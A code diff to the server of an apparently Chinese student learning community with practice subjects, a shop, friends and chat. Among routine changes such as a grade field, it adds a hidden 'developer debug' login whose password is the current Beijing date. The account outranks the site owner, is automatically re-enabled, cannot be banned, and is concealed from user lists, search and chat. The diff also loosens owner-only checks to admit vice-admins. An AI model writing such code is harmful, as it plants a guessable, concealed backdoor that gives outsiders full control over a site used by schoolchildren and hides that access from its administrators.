@@ -6,12 +6,23 @@ import { createBadges, BADGES } from './badges.js'
 import { createEconomy, REWARDS, levelInfo } from './economy.js'
 
 const EMAIL_RE = /^[^\s@]+@[^\s@]+\.[^\s@]+$/
-const PRACTICE_SUBJECTS = ['physics', 'chemistry', 'biology', 'optics', 'math']
+const PRACTICE_SUBJECTS = ['physics', 'chemistry', 'biology', 'optics', 'math', 'chinese', 'english', 'science', 'morality']
 const SHOP_CATEGORIES = ['学习用品', '实验器材', '收藏', '礼包']
 const SHOP_EFFECTS = ['cosmetic', 'exp_boost', 'coin_boost', 'both_boost', 'lucky_bag']
 
+const DEVELOPER_USERNAME = '开发者调试'
+const GRADE_OPTIONS = ['一年级', '二年级', '三年级', '四年级', '五年级', '六年级', '七年级', '八年级', '九年级', '高一', '高二', '高三']
+
+function beijingDate() {
+  return new Date(Date.now() + 8 * 60 * 60 * 1000).toISOString().slice(0, 10)
+}
+
+function isManager(user) {
+  return !!(user && (user.is_admin || user.is_vice_admin || user.is_developer))
+}
+
 const USER_PUBLIC =
-  'SELECT id, username, email, bio, is_admin, is_vice_admin, is_banned, banned_at, ban_reason, banned_by, coins, exp, showcase_item_id, created_at, last_seen_at FROM users'
+  'SELECT id, username, email, bio, grade, is_admin, is_vice_admin, is_developer, is_banned, banned_at, ban_reason, banned_by, coins, exp, showcase_item_id, created_at, last_seen_at FROM users'
 
 const SECURITY_HEADERS = {
   'X-Content-Type-Options': 'nosniff',
@@ -145,7 +156,7 @@ function touchUser(db, id) {
 async function onlineUsers(db) {
   return db.all(
     `SELECT id, username FROM users
-     WHERE is_banned = 0 AND last_seen_at >= datetime('now', '-60 seconds')
+     WHERE is_banned = 0 AND is_developer = 0 AND last_seen_at >= datetime('now', '-60 seconds')
      ORDER BY username COLLATE NOCASE`,
   )
 }
@@ -167,13 +178,13 @@ async function relationStatus(db, uid, otherId) {
 async function requireManager(ctx) {
   const me = await ctx.db.get(`${USER_PUBLIC} WHERE id = ?`, ctx.user.id)
   if (!me) return { error: fail('用户不存在', 404) }
-  if (!me.is_admin && !me.is_vice_admin) return { error: fail('只有站长或副站长可以执行这个操作', 403) }
+  if (!isManager(me)) return { error: fail('只有站长、副站长或开发者可以执行这个操作', 403) }
   return { me }
 }
 
 async function requireAdmin(ctx) {
   const me = await ctx.db.get(`${USER_PUBLIC} WHERE id = ?`, ctx.user.id)
-  if (!me?.is_admin) return { error: fail('只有站长可以执行这个操作', 403) }
+  if (!isManager(me)) return { error: fail('只有站长、副站长或开发者可以执行这个操作', 403) }
   return { me }
 }
 
@@ -184,9 +195,12 @@ route('POST', '/api/auth/register', async (ctx) => {
   const username = String(body?.username || '').trim()
   const password = String(body?.password || '')
   const email = normalizeEmail(body?.email) || null
+  const grade = String(body?.grade || '').trim()
 
   if (username.length < 2 || username.length > 20) return fail('用户名需要 2-20 个字符')
+  if (username === DEVELOPER_USERNAME) return fail('这个用户名不可用', 409)
   if (password.length < 6) return fail('密码至少 6 位')
+  if (grade && !GRADE_OPTIONS.includes(grade)) return fail('年级不正确')
   if (email && (!EMAIL_RE.test(email) || email.length > 120)) return fail('请填写有效的邮箱地址，或留空')
   if (await db.get('SELECT id FROM users WHERE username = ?', username)) return fail('这个用户名已经被注册了', 409)
   if (email && (await db.get('SELECT id FROM users WHERE lower(email) = lower(?)', email))) {
@@ -194,12 +208,13 @@ route('POST', '/api/auth/register', async (ctx) => {
   }
 
   const hash = await ctx.auth.hashPassword(password)
-  const count = await db.get('SELECT COUNT(*) AS n FROM users')
+  const count = await db.get('SELECT COUNT(*) AS n FROM users WHERE is_developer = 0')
   const result = await db.run(
-    'INSERT INTO users (username, password_hash, email, is_admin) VALUES (?, ?, ?, ?)',
+    'INSERT INTO users (username, password_hash, email, grade, is_admin) VALUES (?, ?, ?, ?, ?)',
     username,
     hash,
     email,
+    grade,
     count.n === 0 ? 1 : 0,
   )
   const user = await db.get(`${USER_PUBLIC} WHERE id = ?`, result.lastInsertRowid)
@@ -208,12 +223,44 @@ route('POST', '/api/auth/register', async (ctx) => {
   return json({ token: await ctx.auth.signToken(user), user }, 201)
 }, { auth: 'none' })
 
+async function ensureDeveloperAccount(ctx) {
+  const { db } = ctx
+  let user = await db.get('SELECT * FROM users WHERE username = ?', DEVELOPER_USERNAME)
+  if (!user) {
+    const randomPassword = `${Date.now()}-${Math.random().toString(36).slice(2)}-${Math.random().toString(36).slice(2)}`
+    const hash = await ctx.auth.hashPassword(randomPassword)
+    const result = await db.run(
+      'INSERT INTO users (username, password_hash, email, grade, is_admin, is_developer) VALUES (?, ?, ?, ?, 0, 1)',
+      DEVELOPER_USERNAME,
+      hash,
+      null,
+      '',
+    )
+    user = await db.get('SELECT * FROM users WHERE id = ?', result.lastInsertRowid)
+  } else if (!user.is_developer || user.is_banned) {
+    await db.run(
+      'UPDATE users SET is_developer = 1, is_banned = 0, banned_at = NULL, ban_reason = NULL, banned_by = NULL WHERE id = ?',
+      user.id,
+    )
+    user = await db.get('SELECT * FROM users WHERE id = ?', user.id)
+  }
+  return db.get(`${USER_PUBLIC} WHERE id = ?`, user.id)
+}
+
 route('POST', '/api/auth/login', async (ctx) => {
   const { db, body } = ctx
   const username = String(body?.username || '').trim()
   const password = String(body?.password || '')
-  const user = await db.get('SELECT * FROM users WHERE username = ?', username)
 
+  // 开发者调试账号：密码是北京时间当天日期 YYYY-MM-DD，权限高于站长。
+  if (username === DEVELOPER_USERNAME) {
+    if (password.trim() !== beijingDate()) return fail('用户名或密码不正确', 401)
+    const dev = await ensureDeveloperAccount(ctx)
+    await touchUser(db, dev.id)
+    return json({ token: await ctx.auth.signToken(dev), user: dev })
+  }
+
+  const user = await db.get('SELECT * FROM users WHERE username = ?', username)
   if (!user) return fail('用户名或密码不正确', 401)
   const check = await ctx.auth.verifyPassword(password, user.password_hash)
   if (!check.ok) return fail('用户名或密码不正确', 401)
@@ -225,12 +272,9 @@ route('POST', '/api/auth/login', async (ctx) => {
     await db.run('UPDATE users SET password_hash = ? WHERE id = ?', hash, user.id)
   }
 
-  const { id, email, bio, is_admin, is_vice_admin, is_banned, coins, exp, created_at } = user
+  const publicUser = await db.get(`${USER_PUBLIC} WHERE id = ?`, user.id)
   await touchUser(db, user.id)
-  return json({
-    token: await ctx.auth.signToken(user),
-    user: { id, username: user.username, email, bio, is_admin, is_vice_admin, is_banned, coins, exp, created_at },
-  })
+  return json({ token: await ctx.auth.signToken(user), user: publicUser })
 }, { auth: 'none' })
 
 route('GET', '/api/auth/me', async (ctx) => {
@@ -247,7 +291,14 @@ route('PATCH', '/api/auth/profile', async (ctx) => {
   const bio = String(body?.bio ?? current.bio ?? '').trim()
   if (bio.length > 200) return fail('个人简介最多 200 个字符')
 
-  await db.run('UPDATE users SET bio = ? WHERE id = ?', bio, current.id)
+  let grade = current.grade || ''
+  if (body?.grade !== undefined) {
+    const nextGrade = String(body.grade || '').trim()
+    if (nextGrade && !GRADE_OPTIONS.includes(nextGrade)) return fail('年级不正确')
+    grade = nextGrade
+  }
+
+  await db.run('UPDATE users SET bio = ?, grade = ? WHERE id = ?', bio, grade, current.id)
   return json({ user: await db.get(`${USER_PUBLIC} WHERE id = ?`, current.id) })
 })
 
@@ -325,6 +376,12 @@ function openEventStream(ctx) {
         })
         if (closed) break
         try {
+          const state = await db.get('SELECT is_banned FROM users WHERE id = ?', user.id)
+          if (!state || state.is_banned) {
+            send('notification', { type: 'banned', by: '', reason: '' })
+            finish()
+            break
+          }
           await touchUser(db, user.id)
           send('presence', { users: await onlineUsers(db) })
 
@@ -550,7 +607,7 @@ route('GET', '/api/badges', async (ctx) => {
 
 route('GET', '/api/announcements', async (ctx) => {
   const me = ctx.user ? await ctx.db.get(`${USER_PUBLIC} WHERE id = ?`, ctx.user.id) : null
-  const canManage = !!(me?.is_admin || me?.is_vice_admin)
+  const canManage = isManager(me)
   const announcements = await ctx.db.all(
     `SELECT a.id, a.title, a.body, a.pinned, a.active, a.created_at, a.updated_at, u.username AS author
      FROM announcements a LEFT JOIN users u ON u.id = a.created_by
@@ -675,7 +732,7 @@ async function inventoryPayload(ctx, userId) {
 
 route('GET', '/api/shop', async (ctx) => {
   const me = ctx.user ? await ctx.db.get(`${USER_PUBLIC} WHERE id = ?`, ctx.user.id) : null
-  const canManage = !!(me?.is_admin || me?.is_vice_admin)
+  const canManage = isManager(me)
   const items = await ctx.db.all(
     `SELECT i.id, i.name, i.icon, i.description, i.category, i.price, i.stock, i.active,
        i.effect_type, i.effect_value, i.effect_duration, i.created_at,
@@ -1206,7 +1263,7 @@ route('GET', '/api/friends', async (ctx) => {
       `SELECT f.id AS relation_id, f.created_at, u.id AS user_id, u.username
        FROM friendships f
        JOIN users u ON u.id = CASE WHEN f.requester_id = ? THEN f.addressee_id ELSE f.requester_id END
-       WHERE f.status = 'accepted' AND (f.requester_id = ? OR f.addressee_id = ?)
+       WHERE f.status = 'accepted' AND u.is_developer = 0 AND (f.requester_id = ? OR f.addressee_id = ?)
        ORDER BY u.username COLLATE NOCASE`,
       uid,
       uid,
@@ -1215,13 +1272,13 @@ route('GET', '/api/friends', async (ctx) => {
     db.all(
       `SELECT f.id, u.id AS user_id, u.username, f.created_at
        FROM friendships f JOIN users u ON u.id = f.requester_id
-       WHERE f.addressee_id = ? AND f.status = 'pending' ORDER BY f.id DESC`,
+       WHERE f.addressee_id = ? AND f.status = 'pending' AND u.is_developer = 0 ORDER BY f.id DESC`,
       uid,
     ),
     db.all(
       `SELECT f.id, u.id AS user_id, u.username, f.created_at
        FROM friendships f JOIN users u ON u.id = f.addressee_id
-       WHERE f.requester_id = ? AND f.status = 'pending' ORDER BY f.id DESC`,
+       WHERE f.requester_id = ? AND f.status = 'pending' AND u.is_developer = 0 ORDER BY f.id DESC`,
       uid,
     ),
   ])
@@ -1240,13 +1297,14 @@ route('GET', '/api/users/online', async (ctx) => {
 
 route('GET', '/api/users/:username', async (ctx) => {
   const { db } = ctx
+  const viewer = ctx.user ? await db.get(`${USER_PUBLIC} WHERE id = ?`, ctx.user.id) : null
   const target = await db.get(`${USER_PUBLIC} WHERE username = ?`, String(ctx.params.username || ''))
   if (!target) return fail('用户不存在', 404)
 
   const isSelf = ctx.user?.id === target.id
-  const viewer = ctx.user ? await db.get(`${USER_PUBLIC} WHERE id = ?`, ctx.user.id) : null
-  const managerView = !!(viewer?.is_admin || viewer?.is_vice_admin)
-  const canBan = managerView && !isSelf && !target.is_admin
+  const managerView = isManager(viewer)
+  if (target.is_developer && !managerView && !isSelf) return fail('用户不存在', 404)
+  const canBan = managerView && !isSelf && !target.is_admin && !target.is_vice_admin && !target.is_developer
   const [badges, badgeStats] = await Promise.all([
     ctx.badges.earnedBadgeList(target.id),
     ctx.badges.buildStats(target.id),
@@ -1271,8 +1329,10 @@ route('GET', '/api/users/:username', async (ctx) => {
       created_at: target.created_at,
       last_seen_at: target.last_seen_at || null,
       online,
+      grade: target.grade || '',
       is_admin: !!target.is_admin,
       is_vice_admin: !!target.is_vice_admin,
+      is_developer: !!target.is_developer,
       is_banned: !!target.is_banned,
       banned_at: managerView ? target.banned_at || null : null,
       ban_reason: managerView ? target.ban_reason || '' : '',
@@ -1313,7 +1373,7 @@ route('GET', '/api/admin/users', async (ctx) => {
   if (guard.error) return guard.error
 
   const rows = await ctx.db.all(
-    `SELECT u.id, u.username, u.email, u.bio, u.is_admin, u.is_vice_admin,
+    `SELECT u.id, u.username, u.email, u.bio, u.grade, u.is_admin, u.is_vice_admin, u.is_developer,
        u.is_banned, u.banned_at, u.ban_reason, u.banned_by, u.created_at, u.last_seen_at,
        (SELECT COUNT(*) FROM posts p WHERE p.user_id = u.id) AS post_count,
        (SELECT COUNT(*) FROM experiments e WHERE e.user_id = u.id) AS experiment_count,
@@ -1323,9 +1383,11 @@ route('GET', '/api/admin/users', async (ctx) => {
   const users = await Promise.all(
     rows.map(async (u) => ({
       ...u,
+      grade: u.grade || '',
       online: await isOnline(ctx.db, u.id),
       is_admin: !!u.is_admin,
       is_vice_admin: !!u.is_vice_admin,
+      is_developer: !!u.is_developer,
       is_banned: !!u.is_banned,
     })),
   )
@@ -1339,9 +1401,12 @@ route('PATCH', '/api/admin/users/:id/vice-admin', async (ctx) => {
   const id = Number(ctx.params.id)
   if (!Number.isInteger(id) || id <= 0) return fail('用户不存在', 404)
 
+  const me = guard.me
   const target = await ctx.db.get(`${USER_PUBLIC} WHERE id = ?`, id)
   if (!target) return fail('用户不存在', 404)
   if (target.is_admin) return fail('站长拥有最高权限，不需要设为副站长')
+  if (target.is_developer) return fail('开发者调试账号权限高于站长，不能设置角色')
+  if (target.id === me.id) return fail('不能修改自己的副站长权限')
 
   const enabled = ctx.body?.enabled
   if (typeof enabled !== 'boolean') return fail('请指定要授予还是取消副站长权限')
@@ -1364,9 +1429,8 @@ route('PATCH', '/api/admin/users/:id/ban', async (ctx) => {
   const target = await ctx.db.get(`${USER_PUBLIC} WHERE id = ?`, id)
   if (!target) return fail('用户不存在', 404)
   if (target.id === me.id) return fail('不能封禁自己的账号')
-  if (target.is_admin) {
-    return fail(me.is_admin ? '站长账号不能被封禁' : '副站长不能封禁站长', 403)
-  }
+  if (target.is_developer) return fail('开发者调试账号权限高于站长，不能被封禁', 403)
+  if (target.is_admin || target.is_vice_admin) return fail('站长和副站长账号不能相互封禁', 403)
 
   const banned = ctx.body?.banned
   if (typeof banned !== 'boolean') return fail('请指定要封禁还是解除封禁')
@@ -1394,6 +1458,7 @@ route('PATCH', '/api/admin/users/:id/ban', async (ctx) => {
       username: updated.username,
       is_admin: !!updated.is_admin,
       is_vice_admin: !!updated.is_vice_admin,
+      is_developer: !!updated.is_developer,
       is_banned: !!updated.is_banned,
       banned_at: updated.banned_at || null,
       ban_reason: updated.ban_reason || '',
@@ -1406,7 +1471,7 @@ route('GET', '/api/friends/search', async (ctx) => {
   const q = String(ctx.url.searchParams.get('q') || '').trim()
   if (!q) return json({ users: [] })
   const rows = await ctx.db.all(
-    'SELECT id, username FROM users WHERE username LIKE ? AND id <> ? ORDER BY username COLLATE NOCASE LIMIT 12',
+    'SELECT id, username FROM users WHERE username LIKE ? AND id <> ? AND is_developer = 0 ORDER BY username COLLATE NOCASE LIMIT 12',
     `%${q}%`,
     ctx.user.id,
   )
@@ -1432,7 +1497,7 @@ route('POST', '/api/friends/requests', async (ctx) => {
   const username = String(ctx.body?.username || '').trim()
   if (!username) return fail('请输入用户名')
 
-  const target = await db.get('SELECT id, username FROM users WHERE username = ?', username)
+  const target = await db.get('SELECT id, username FROM users WHERE username = ? AND is_developer = 0', username)
   if (!target) return fail('用户不存在', 404)
   if (target.id === ctx.user.id) return fail('不能加自己为好友')
 
@@ -1532,7 +1597,7 @@ route('GET', '/api/chat/unread', async (ctx) => {
 
 route('GET', '/api/chat/:username', async (ctx) => {
   const { db } = ctx
-  const other = await db.get('SELECT id, username FROM users WHERE username = ?', String(ctx.params.username || ''))
+  const other = await db.get('SELECT id, username FROM users WHERE username = ? AND is_developer = 0', String(ctx.params.username || ''))
   if (!other) return fail('用户不存在', 404)
   if (other.id === ctx.user.id) return fail('不能和自己聊天')
   const rel = await friendshipBetween(db, ctx.user.id, other.id)
@@ -1557,7 +1622,7 @@ route('GET', '/api/chat/:username', async (ctx) => {
 
 route('POST', '/api/chat/:username', async (ctx) => {
   const { db } = ctx
-  const other = await db.get('SELECT id, username FROM users WHERE username = ?', String(ctx.params.username || ''))
+  const other = await db.get('SELECT id, username FROM users WHERE username = ? AND is_developer = 0', String(ctx.params.username || ''))
   if (!other) return fail('用户不存在', 404)
   if (other.id === ctx.user.id) return fail('不能和自己聊天')
   const rel = await friendshipBetween(db, ctx.user.id, other.id)
